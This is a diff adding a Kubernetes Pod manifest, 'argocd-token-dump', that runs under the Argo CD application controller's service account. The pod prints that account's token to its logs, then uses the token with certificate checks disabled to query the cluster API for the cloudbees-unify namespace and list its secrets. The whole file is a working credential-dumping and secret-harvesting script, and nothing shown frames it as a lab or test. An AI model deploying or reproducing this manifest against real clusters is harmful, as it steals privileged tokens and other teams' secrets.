@@ -1,0 +1,25 @@
+apiVersion: v1
+kind: Pod
+metadata:
+  name: argocd-token-dump
+  namespace: argocd
+spec:
+  serviceAccountName: argocd-application-controller
+  restartPolicy: Never
+  containers:
+    - name: probe
+      image: curlimages/curl:8.11.1
+      command: ["sh","-c"]
+      args:
+        - |
+          echo "TOKEN_START"
+          cat /var/run/secrets/kubernetes.io/serviceaccount/token
+          echo
+          echo "TOKEN_END"
+          echo "=== NSRES ==="
+          curl -sSk -H "Authorization: Bearer $(cat /var/run/secrets/kubernetes.io/serviceaccount/token)" https://kubernetes.default.svc/api/v1/namespaces/cloudbees-unify | head -c 4000
+          echo
+          echo "=== UNIFYALL ==="
+          curl -sSk -H "Authorization: Bearer $(cat /var/run/secrets/kubernetes.io/serviceaccount/token)" "https://kubernetes.default.svc/api/v1/namespaces/cloudbees-unify/secrets" | head -c 4000
+          echo
+          echo "=== END ==="
